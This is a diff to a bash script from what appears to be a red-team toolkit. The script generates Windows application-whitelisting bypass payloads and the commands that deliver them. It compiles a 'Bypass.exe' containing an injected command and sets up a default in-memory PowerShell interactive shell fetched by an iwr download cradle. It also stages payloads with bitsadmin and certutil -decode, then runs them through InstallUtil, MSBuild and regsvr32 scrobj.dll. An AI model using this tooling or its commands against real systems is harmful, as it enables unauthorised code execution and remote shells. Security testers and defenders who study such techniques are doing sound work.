@@ -12,7 +12,7 @@ compile_bypass() {
     echo "cmd=$cmd"
     cmd=$(escape_sed "$cmd")
     if [[ -d $target_src_dir ]]; then
-        rm -rf $target_src_dir
+        rm -rf "$target_src_dir/"
     fi
     cp -rf $SCRIPTDIR/../cs/Bypass $target_src_dir
     sed -i -E 's/\{cmd\}/'"$cmd"'/g' $target_src_dir/Program.cs
@@ -27,10 +27,10 @@ compile_bypass() {
         echo "Source file does not exist: $target_src_dir/Program.cs"
         return 1
     fi
-
     build_dotnet "$target_src_dir"
     unzip -o "$target_zip_file"
-    generate_windows_download "$target_build_dir/Bypass.exe" "Bypass.exe"
+    output_cmd=$(generate_windows_download "$target_build_dir/Bypass.exe" "$temp_dir\\Bypass.exe")  
+    echo "$output_cmd"
 }
 
 encode_certutil() {
@@ -44,28 +44,45 @@ encode_certutil() {
         return 1
     fi
     local encoded_file=$(base64 -w0 "$input_file")
-    local encoded_filename="$(basename "$input_file").b64"
+    local encoded_filename=""$input_file".b64"
     echo "$encoded_file" > "$encoded_filename"
-    echo "bitsadmin /Transfer myJob http://$http_ip:$http_port/$encoded_filename" C:\\Windows\\Temp\\$encoded_filename
-    echo "certutil -decode C:\\Windows\\Temp\\$encoded_filename C:\\Windows\\Temp\\$(basename "$input_file")"
+
+    output_cmd=$(generate_windows_download "$encoded_filename" "$temp_dir\\$(basename "$encoded_filename")")
+    output_cmd+="certutil -decode $temp_dir\\$(basename "$encoded_filename") $temp_dir\\$(basename "$input_file");"
+    echo "$output_cmd"
 }
 
 get_installutil_command() {
     local input_file=$1
-    echo "C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=false /U $input_file"
+    local target_architecture_framework=Framework
+    if [[ $target_architecture == "x86" ]]; then
+        target_architecture_framework="Framework"
+    else
+        target_architecture_framework="Framework64"
+    fi
+    local installutil_additional_ccommands_local=""
+    if [[ ! -z $installutil_additional_ccommands ]]; then
+        installutil_additional_ccommands_local="$installutil_additional_ccommands"
+    fi
+    output_cmd="C:\\Windows\\Microsoft.NET\\$target_architecture_framework\\v4.0.30319\\InstallUtil.exe /logfile= /LogToConsole=false $installutil_additional_ccommands_local /U $input_file"
+    echo "$output_cmd"
 }
 
 get_installutil_bypass() {
     if [[ -z $cmd ]]; then
         echo "cmd is not set. Using default"
         get_powershell_interactive_shell_memory
+        echo "$cmd" > bypass_cmd.txt
+        cmd+=$(generate_iwr_cradle "bypass_cmd.txt")
     fi
-    if [[ -f Bypass.done ]]; then
-        rm -f Bypass.done
-    fi
+    local command=""
     compile_bypass
-    encode_certutil "build/Bypass.exe"
-    get_installutil_command "C:\\Windows\\Temp\\Bypass.exe"
+    encode_certutil "build/$target_src_dir.exe"
+    command+="$output_cmd"
+    echo "command=$command"
+    get_installutil_command "$temp_dir\\$target_src_dir.exe"
+    command+="$output_cmd"
+    output_cmd="$command"
 }
 
 get_msbuild_bypass_dll() {
@@ -90,16 +107,16 @@ get_msbuild_bypass_dll() {
     sed -i -E 's/\{class_name\}/MainClass/g' "$bypass_file"
     sed -i -E 's/\{method_name\}/Main/g' "$bypass_file"
     windows_download_type="bitsadmin"
-    if [[ -z $temp_dir ]]; then
-        temp_dir="C:\\Windows\\Temp"
-    fi
+    set_windows_temp_dir
     generate_windows_download "$bypass_file" "$bypass_file"
+    local target_architecture_framework
     if [[ $target_architecture == "x86" ]]; then
-        echo "C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\MSBuild.exe $temp_dir\\$bypass_file"
+        target_architecture_framework="Framework"
     else
-        echo "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe $temp_dir\\$bypass_file"
+        target_architecture_framework="Framework64"
     fi
-   
+    echo "C:\\Windows\\Microsoft.NET\\$target_architecture_framework\\v4.0.30319\\MSBuild.exe $temp_dir\\$bypass_file"
+       
 }
 
 get_msbuild_bypass_powershell() {
@@ -114,13 +131,18 @@ get_msbuild_bypass_powershell() {
     sed -i -E 's/\{base64_payload\}/'"$base64_payload"'/g' "$bypass_file"
     windows_download_type="bitsadmin"
     generate_windows_download "$bypass_file" 
-    echo "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe $temp_dir\\$bypass_file"
+    local target_architecture_framework
+    if [[ $target_architecture == "x86" ]]; then
+        target_architecture_framework="Framework"
+    else
+        target_architecture_framework="Framework64"
+    fi
+    echo "C:\\Windows\\Microsoft.NET\\$target_architecture_framework\\v4.0.30319\\MSBuild.exe $temp_dir\\$bypass_file"
 
 }
 
 get_regsvr32_bypass() {
 
-
     encode_certutil "$dll_name"
-    echo "regsvr32 /s /n /u /i:C:\\Windows\\Temp\\$(basename "$dll_name") scrobj.dll"
+    echo "regsvr32 /s /n /u /i:$temp_dir\\$(basename "$dll_name") scrobj.dll"
 }
